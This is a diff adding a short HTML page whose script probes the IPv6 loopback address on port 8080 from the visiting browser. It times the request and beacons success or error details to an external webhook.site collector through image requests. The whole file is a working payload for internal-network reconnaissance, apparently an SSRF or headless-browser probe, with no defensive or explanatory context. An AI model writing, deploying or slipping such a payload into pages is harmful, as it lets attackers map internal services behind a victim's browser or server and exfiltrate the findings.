@@ -1,0 +1,6 @@
+<!doctype html><html><head><title>v6loop</title></head><body><p>x</p><script>var H="https://webhook.site/6d50636f-446a-4a57-96e8-45bc77adf453";function b(t){(new Image()).src=H+"/b/"+encodeURIComponent(t);}
+var T0=performance.now();
+fetch("http://[::1]:8080/",{mode:"no-cors",cache:"no-store",signal:AbortSignal.timeout(9000)})
+.then(function(r){b("OK|v6loop|"+Math.round(performance.now()-T0)+"ms|"+r.type+"|"+r.status);})
+.catch(function(e){b("ERR|v6loop|"+Math.round(performance.now()-T0)+"ms|"+String(e).slice(0,60));});
+</script></body></html>
